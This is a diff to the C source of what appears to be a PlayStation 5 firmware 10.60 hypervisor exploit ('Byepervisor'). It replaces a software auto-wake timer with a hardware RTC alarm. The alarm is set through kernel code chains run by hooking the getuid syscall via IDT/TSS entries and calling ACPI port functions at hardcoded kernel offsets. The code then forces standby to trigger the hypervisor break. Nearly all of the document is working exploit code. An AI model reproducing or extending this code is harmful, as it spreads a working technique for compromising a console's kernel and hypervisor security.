@@ -5,7 +5,7 @@
 #include <stdint.h>
 #include <pthread.h>
 #include <unistd.h>
-#include <dlfcn.h>
+#include <sys/syscall.h>
 #include <ps5/kernel.h>
 #include "kdlsym.h"
 #include "khook.h"
@@ -15,15 +15,14 @@ extern unsigned char break_hv[];
 extern unsigned int break_hv_len;
 extern int send_1060_result(const char *result);
 int sceSystemStateMgrEnterStandby(void);
-int sceSystemStateMgrStartVshAutoUpdateTimer(void);
-int sceRegMgrGetBin(long key, void *value, int size);
-int sceRegMgrSetBin(long key, const void *value, int size);
 
-#define SYSTEM_UPDATE_NEXT_CHECK 0x02800700L
-#define SCE_RTC_TICKS_PER_SECOND 1000000ULL
-#define AUTO_WAKE_DELAY_SECONDS 60ULL
+#define AUTO_WAKE_DELAY_SECONDS 60U
 #define MINI_SYSCORE_REPEAT_CHECK_VA 0x401915ULL
 #define MINI_SYSCORE_REPEAT_BRANCH_OFFSET 12U
+#define ACPI_OS_READ_PORT_OFFSET 0x906b80ULL
+#define ACPI_OS_WRITE_PORT_OFFSET 0x906bb0ULL
+#define ACPI_ENABLE_EVENT_OFFSET 0x6beca0ULL
+#define ACPI_CLEAR_EVENT_OFFSET 0x6bed50ULL
 
 #define NCPU 16
 #define AP_PA 0x3ffff000ULL
@@ -62,90 +61,6 @@ static void send_arm_report_async(const char *report)
     printf("10.60 could not start async arm-report thread\n");
 }
 
-static int restore_vsh_auto_update_next_check(uint64_t saved)
-{
-  uint64_t verify = ~saved;
-  int rc = sceRegMgrSetBin(SYSTEM_UPDATE_NEXT_CHECK, &saved, sizeof(saved));
-
-  if (rc == 0)
-    rc = sceRegMgrGetBin(SYSTEM_UPDATE_NEXT_CHECK, &verify, sizeof(verify));
-  if (rc == 0 && verify != saved)
-    rc = -1;
-
-  printf("10.60 auto-wake: restore next_check=%016lx rc=0x%x\n", saved, rc);
-  return rc;
-}
-
-static int arm_vsh_auto_update_wake(uint64_t delay_seconds,
-                                    uint64_t *scheduled_tick,
-                                    uint64_t *saved_tick,
-                                    int *timer_result)
-{
-  typedef int (*rtc_get_current_tick_fn)(uint64_t *);
-  void *rtc;
-  rtc_get_current_tick_fn get_tick;
-  uint64_t saved = 0, now = 0, wake, verify = 0;
-  int rc, timer_rc;
-
-  *timer_result = -1;
-
-  rc = sceRegMgrGetBin(SYSTEM_UPDATE_NEXT_CHECK, &saved, sizeof(saved));
-  if (rc != 0) {
-    printf("10.60 auto-wake: read next_check failed: 0x%x\n", rc);
-    return rc;
-  }
-
-  rtc = dlopen("libSceRtc.sprx", RTLD_LAZY);
-  if (!rtc) {
-    printf("10.60 auto-wake: dlopen(libSceRtc.sprx) failed: %s\n", dlerror());
-    return -1;
-  }
-  get_tick = (rtc_get_current_tick_fn)dlsym(rtc, "sceRtcGetCurrentTick");
-  if (!get_tick) {
-    printf("10.60 auto-wake: dlsym(sceRtcGetCurrentTick) failed: %s\n",
-           dlerror());
-    dlclose(rtc);
-    return -1;
-  }
-
-  rc = get_tick(&now);
-  dlclose(rtc);
-  if (rc != 0) {
-    printf("10.60 auto-wake: sceRtcGetCurrentTick failed: 0x%x\n", rc);
-    return rc;
-  }
-  if (delay_seconds > UINT64_MAX / SCE_RTC_TICKS_PER_SECOND ||
-      now > UINT64_MAX - delay_seconds * SCE_RTC_TICKS_PER_SECOND)
-    return -1;
-  wake = now + delay_seconds * SCE_RTC_TICKS_PER_SECOND;
-
-  rc = sceRegMgrSetBin(SYSTEM_UPDATE_NEXT_CHECK, &wake, sizeof(wake));
-  if (rc != 0)
-    return rc;
-  rc = sceRegMgrGetBin(SYSTEM_UPDATE_NEXT_CHECK, &verify, sizeof(verify));
-  if (rc != 0 || verify != wake) {
-    restore_vsh_auto_update_next_check(saved);
-    return rc != 0 ? rc : -1;
-  }
-
-  /*
-   * StartVshAutoUpdateTimer posts request bit 0x01000000. The separate
-   * VshAutoUpdate export posts immediate-action bit 0x02000000; do not post
-   * that second request when the goal is to leave the timer armed for S3.
-   */
-  timer_rc = sceSystemStateMgrStartVshAutoUpdateTimer();
-  *timer_result = timer_rc;
-  if (timer_rc != 0) {
-    restore_vsh_auto_update_next_check(saved);
-    return timer_rc;
-  }
-
-  *scheduled_tick = wake;
-  *saved_tick = saved;
-  printf("10.60 auto-wake: deadline=%016lx start_timer=0x%x\n",
-         wake, timer_rc);
-  return 0;
-}
 
 
 static int readq(uint64_t va, uint64_t *out);
@@ -277,6 +192,215 @@ static int checked_q(uint64_t va, uint64_t value)
 {
   uint64_t actual;
   return writeq(va, value) || readq(va, &actual) || actual != value ? -1 : 0;
+}
+
+#define RTC_CHAIN_SCRATCH_OFFSET 0x4000ULL
+#define RTC_DATA_OFFSET 0x3600ULL
+#define RTC_MARKER_OFFSET 0x38f0ULL
+#define RTC_CHAIN_MARK 0x5254432d43414c4cULL
+#define RTC_PORT_INDEX 0x70U
+#define RTC_PORT_DATA 0x71U
+#define RTC_REG_SECONDS 0x00U
+#define RTC_REG_SECONDS_ALARM 0x01U
+#define RTC_REG_MINUTES 0x02U
+#define RTC_REG_MINUTES_ALARM 0x03U
+#define RTC_REG_HOURS 0x04U
+#define RTC_REG_HOURS_ALARM 0x05U
+#define RTC_REG_STATUS_B 0x0bU
+#define RTC_REG_STATUS_C 0x0cU
+#define RTC_STATUS_B_24H 0x02U
+#define RTC_STATUS_B_BINARY 0x04U
+#define RTC_STATUS_B_AIE 0x20U
+#define RTC_STATUS_B_SET 0x80U
+#define ACPI_EVENT_RTC 4U
+
+typedef struct {
+  uint8_t status_b;
+  uint8_t seconds_alarm;
+  uint8_t minutes_alarm;
+  uint8_t hours_alarm;
+} rtc_saved_t;
+
+static int getuid_hook_target(uint64_t *target)
+{
+  uint64_t proc, vector, table, count;
+
+  proc = kernel_get_proc(getpid());
+  if (!target || !proc || readq(proc + 0xa00, &vector) || !vector ||
+      readq(vector, &count) || count != 734 ||
+      readq(vector + 8, &table) || !table ||
+      readq(table + (uint64_t)SYS_getuid * 0x30 + 8, target) ||
+      *target < ktext(0) || *target >= KERNEL_ADDRESS_DATA_BASE)
+    return -1;
+  return 0;
+}
+
+static int execute_kernel_chain(uint64_t cave, uint64_t idt, uint64_t tss,
+                                kh_chain_t *chain)
+{
+  khook_t hook;
+  uint64_t target, marker = 0;
+  int rc;
+
+  if (!chain || getuid_hook_target(&target) ||
+      checked_q(cave + RTC_MARKER_OFFSET, 0) ||
+      kh_chain_store(chain, cave + RTC_MARKER_OFFSET, RTC_CHAIN_MARK) ||
+      chain->err ||
+      kh_init(&hook, readk, writek, ktext(0),
+              cave + RTC_CHAIN_SCRATCH_OFFSET, 6))
+    return -1;
+  hook.tss_stride = 0x68;
+  hook.oneshot = 1;
+  kh_set_tables(&hook, idt, tss);
+  kh_set_core(&hook, 0);
+  kh_set_hook_target(&hook, target);
+  kh_set_resume_rsi(&hook, 0);
+  kh_set_resume_rdx(&hook, 0);
+  rc = kh_install(&hook, chain);
+  if (rc)
+    return rc;
+  kh_trigger(&hook);
+  (void)syscall(SYS_getuid);
+  rc = readq(cave + RTC_MARKER_OFFSET, &marker);
+  if (kh_restore(&hook) != 0)
+    return -2;
+  return rc == 0 && marker == RTC_CHAIN_MARK ? 0 : -3;
+}
+
+static void rtc_chain_write(kh_chain_t *chain, uint32_t reg, uint32_t value)
+{
+  kh_chain_call(chain, ktext(ACPI_OS_WRITE_PORT_OFFSET), 3,
+                RTC_PORT_INDEX, reg, 8);
+  kh_chain_call(chain, ktext(ACPI_OS_WRITE_PORT_OFFSET), 3,
+                RTC_PORT_DATA, value, 8);
+}
+
+static void rtc_chain_read(kh_chain_t *chain, uint64_t destination,
+                           uint32_t reg)
+{
+  kh_chain_call(chain, ktext(ACPI_OS_WRITE_PORT_OFFSET), 3,
+                RTC_PORT_INDEX, reg, 8);
+  kh_chain_call(chain, ktext(ACPI_OS_READ_PORT_OFFSET), 3,
+                RTC_PORT_DATA, destination, 8);
+}
+
+static int rtc_decode(uint8_t value, int binary)
+{
+  return binary ? value : (value & 0xf) + ((value >> 4) & 0xf) * 10;
+}
+
+static uint8_t rtc_encode(int value, int binary)
+{
+  return binary ? (uint8_t)value :
+      (uint8_t)(((value / 10) << 4) | (value % 10));
+}
+
+static int arm_hardware_rtc_wake(uint64_t cave, uint64_t idt, uint64_t tss,
+                                 unsigned delay_seconds,
+                                 rtc_saved_t *saved)
+{
+  uint8_t chain_bytes[0x800];
+  kh_chain_t chain;
+  uint64_t raw[8] = {0};
+  uint64_t data = cave + RTC_DATA_OFFSET;
+  int binary, hour24, second, minute, hour, total;
+  uint8_t alarm_second, alarm_minute, alarm_hour, status_b;
+
+  for (unsigned i = 0; i < 8; ++i)
+    if (checked_q(data + (uint64_t)i * 8, 0))
+      return -1;
+  kh_chain_init(&chain, chain_bytes, sizeof(chain_bytes));
+  rtc_chain_read(&chain, data + 0x00, RTC_REG_STATUS_B);
+  rtc_chain_read(&chain, data + 0x08, RTC_REG_SECONDS);
+  rtc_chain_read(&chain, data + 0x10, RTC_REG_MINUTES);
+  rtc_chain_read(&chain, data + 0x18, RTC_REG_HOURS);
+  rtc_chain_read(&chain, data + 0x20, RTC_REG_SECONDS_ALARM);
+  rtc_chain_read(&chain, data + 0x28, RTC_REG_MINUTES_ALARM);
+  rtc_chain_read(&chain, data + 0x30, RTC_REG_HOURS_ALARM);
+  rtc_chain_read(&chain, data + 0x38, RTC_REG_SECONDS);
+  if (execute_kernel_chain(cave, idt, tss, &chain))
+    return -2;
+  for (unsigned i = 0; i < 8; ++i)
+    if (readq(data + (uint64_t)i * 8, &raw[i]))
+      return -3;
+  if (((uint8_t)raw[1] & 0x7f) != ((uint8_t)raw[7] & 0x7f))
+    return -4;
+
+  status_b = (uint8_t)raw[0];
+  binary = (status_b & RTC_STATUS_B_BINARY) != 0;
+  hour24 = (status_b & RTC_STATUS_B_24H) != 0;
+  second = rtc_decode((uint8_t)raw[1] & 0x7f, binary);
+  minute = rtc_decode((uint8_t)raw[2] & 0x7f, binary);
+  if (hour24) {
+    hour = rtc_decode((uint8_t)raw[3] & 0x7f, binary);
+  } else {
+    uint8_t raw_hour = (uint8_t)raw[3];
+    hour = rtc_decode(raw_hour & 0x7f, binary) % 12;
+    if (raw_hour & 0x80)
+      hour += 12;
+  }
+  if (second > 59 || minute > 59 || hour > 23)
+    return -5;
+
+  total = (hour * 3600 + minute * 60 + second +
+           (int)delay_seconds) % 86400;
+  second = total % 60;
+  minute = total / 60 % 60;
+  hour = total / 3600;
+  alarm_second = rtc_encode(second, binary);
+  alarm_minute = rtc_encode(minute, binary);
+  if (hour24) {
+    alarm_hour = rtc_encode(hour, binary);
+  } else {
+    int hour12 = hour % 12;
+    if (hour12 == 0)
+      hour12 = 12;
+    alarm_hour = rtc_encode(hour12, binary);
+    if (hour >= 12)
+      alarm_hour |= 0x80;
+  }
+
+  kh_chain_init(&chain, chain_bytes, sizeof(chain_bytes));
+  rtc_chain_write(&chain, RTC_REG_STATUS_B,
+                  (status_b | RTC_STATUS_B_SET) & ~RTC_STATUS_B_AIE);
+  rtc_chain_write(&chain, RTC_REG_SECONDS_ALARM, alarm_second);
+  rtc_chain_write(&chain, RTC_REG_MINUTES_ALARM, alarm_minute);
+  rtc_chain_write(&chain, RTC_REG_HOURS_ALARM, alarm_hour);
+  rtc_chain_read(&chain, data + 0x20, RTC_REG_STATUS_C);
+  rtc_chain_write(&chain, RTC_REG_STATUS_B,
+                  status_b | RTC_STATUS_B_AIE);
+  kh_chain_call(&chain, ktext(ACPI_ENABLE_EVENT_OFFSET), 2,
+                ACPI_EVENT_RTC, 0, 0);
+  if (execute_kernel_chain(cave, idt, tss, &chain))
+    return -6;
+
+  saved->status_b = status_b;
+  saved->seconds_alarm = (uint8_t)raw[4];
+  saved->minutes_alarm = (uint8_t)raw[5];
+  saved->hours_alarm = (uint8_t)raw[6];
+  printf("10.60 hardware wake: CMOS %02d:%02d:%02d status_b=%02x\n",
+         hour, minute, second, status_b);
+  return 0;
+}
+
+static int disarm_hardware_rtc_wake(uint64_t cave, uint64_t idt,
+                                    uint64_t tss, const rtc_saved_t *saved)
+{
+  uint8_t chain_bytes[0x500];
+  kh_chain_t chain;
+
+  kh_chain_init(&chain, chain_bytes, sizeof(chain_bytes));
+  rtc_chain_write(&chain, RTC_REG_STATUS_B,
+                  (saved->status_b | RTC_STATUS_B_SET) &
+                  ~RTC_STATUS_B_AIE);
+  rtc_chain_write(&chain, RTC_REG_SECONDS_ALARM, saved->seconds_alarm);
+  rtc_chain_write(&chain, RTC_REG_MINUTES_ALARM, saved->minutes_alarm);
+  rtc_chain_write(&chain, RTC_REG_HOURS_ALARM, saved->hours_alarm);
+  rtc_chain_write(&chain, RTC_REG_STATUS_B, saved->status_b);
+  rtc_chain_read(&chain, cave + RTC_DATA_OFFSET + 0x40, RTC_REG_STATUS_C);
+  kh_chain_call(&chain, ktext(ACPI_CLEAR_EVENT_OFFSET), 1,
+                ACPI_EVENT_RTC, 0, 0);
+  return execute_kernel_chain(cave, idt, tss, &chain);
 }
 
 // Walk the live kernel CR3 directly: the SDK's 13.x recursive-map globals
@@ -458,9 +582,10 @@ int hv1060_run(void)
   kh_chain_t chain;
   uint8_t chain_buf[0x800], source[0x800] = {0};
   uint64_t armed_gate, armed_ist, expected_gate, pivot;
-  uint64_t wake_tick = 0, saved_next_check = 0, mini_patch_pa = 0;
+  uint64_t mini_patch_pa = 0;
+  rtc_saved_t saved_rtc = {0};
   char arm_report[256];
-  int autowake_rc = -1, mini_patch_rc = -1, timer_rc = -1;
+  int autowake_rc = -1, mini_patch_rc = -1, rtc_armed = 0;
   int db_ist, r, rollback_error;
 
   if (kernel_get_fw_version() != 0x10600006 ||
@@ -560,6 +685,19 @@ int hv1060_run(void)
       r = -11;
       goto rollback;
     }
+  mini_patch_rc = patch_mini_syscore_repeat_suspend(&mini_patch_pa);
+  if (mini_patch_rc != 0) {
+    r = -18;
+    goto rollback;
+  }
+  autowake_rc = arm_hardware_rtc_wake(cave, idt, tss,
+                                       AUTO_WAKE_DELAY_SECONDS,
+                                       &saved_rtc);
+  if (autowake_rc != 0) {
+    r = -19;
+    goto rollback;
+  }
+  rtc_armed = 1;
   r = kh_install(&hook, &chain);
   if (r) {
     r = -12;
@@ -586,36 +724,18 @@ int hv1060_run(void)
     }
     return -16;
   }
-  mini_patch_rc = patch_mini_syscore_repeat_suspend(&mini_patch_pa);
-  if (mini_patch_rc == 0)
-    autowake_rc = arm_vsh_auto_update_wake(AUTO_WAKE_DELAY_SECONDS,
-                                            &wake_tick, &saved_next_check,
-                                            &timer_rc);
-  if (mini_patch_rc == 0 && autowake_rc != 0) {
-    restore_mini_syscore_repeat_suspend(mini_patch_pa);
-    mini_patch_pa = 0;
-  }
   snprintf(arm_report, sizeof(arm_report),
-           "BYEPERVISOR_1060_ARMED gate=%016lx ist6=%016lx state=%016lx autowake=%d mini=%x start_timer=%x tick=%016lx\n",
-           armed_gate, armed_ist, state,
-           mini_patch_rc == 0 && autowake_rc == 0, mini_patch_rc, timer_rc,
-           wake_tick);
+           "BYEPERVISOR_1060_ARMED gate=%016lx ist6=%016lx state=%016lx autowake=%d mini=%x rtc=%x\n",
+           armed_gate, armed_ist, state, autowake_rc == 0, mini_patch_rc,
+           autowake_rc);
   printf("%s", arm_report);
   send_arm_report_async(arm_report);
-  if (mini_patch_rc == 0 && autowake_rc == 0)
-    notifyf("Byepervisor 10.60 armed; automatic wake in %lus; rest in 3 seconds",
-            (unsigned long)AUTO_WAKE_DELAY_SECONDS);
-  else
-    notifyf("10.60 automatic wake setup failed (mini=0x%x timer=0x%x); manual wake required",
-            mini_patch_rc, autowake_rc);
+  notifyf("Byepervisor 10.60 armed; hardware RTC wake in %us; rest in 3 seconds",
+          AUTO_WAKE_DELAY_SECONDS);
 
   sleep(3);
   r = sceSystemStateMgrEnterStandby();
   if (r != 0) {
-    if (autowake_rc == 0)
-      restore_vsh_auto_update_next_check(saved_next_check);
-    if (mini_patch_pa)
-      restore_mini_syscore_repeat_suspend(mini_patch_pa);
     notifyf("10.60 automatic rest request failed (0x%x); rolling back hook", r);
     goto rollback;
   }
@@ -623,14 +743,12 @@ int hv1060_run(void)
   for (;;) {
     r = check_results(cave, tss, saved, gate[0], gate[1]);
     if (r) {
-      if (mini_patch_pa) {
-        int mini_restore_rc =
-            restore_mini_syscore_repeat_suspend(mini_patch_pa);
-        int timer_restore_rc = autowake_rc == 0 ?
-            restore_vsh_auto_update_next_check(saved_next_check) : 0;
-        notifyf("10.60 auto-wake resume: mini=0x%x timer=0x%x",
-                mini_restore_rc, timer_restore_rc);
-      }
+      int rtc_restore_rc = rtc_armed && (r == 1 || r == -4) ?
+          disarm_hardware_rtc_wake(cave, idt, tss, &saved_rtc) : 0;
+      int mini_restore_rc = mini_patch_pa ?
+          restore_mini_syscore_repeat_suspend(mini_patch_pa) : 0;
+      notifyf("10.60 hardware wake resume: rtc=0x%x mini=0x%x",
+              rtc_restore_rc, mini_restore_rc);
       return r == 1 ? 0 : r;
     }
     sceKernelSleep(1);
@@ -642,6 +760,10 @@ rollback:
   rollback_error |= checked_q(idt + 16, gate[0]);
   rollback_error |= restore_ists(tss, saved);
   rollback_error |= checked_q(cave + CAVE_STATE, 0);
+  if (mini_patch_pa)
+    rollback_error |= restore_mini_syscore_repeat_suspend(mini_patch_pa);
+  if (!rollback_error && rtc_armed)
+    rollback_error |= disarm_hardware_rtc_wake(cave, idt, tss, &saved_rtc);
   if (rollback_error) {
     notifyf("10.60 hook rollback failed; cold reboot required");
     return -13;
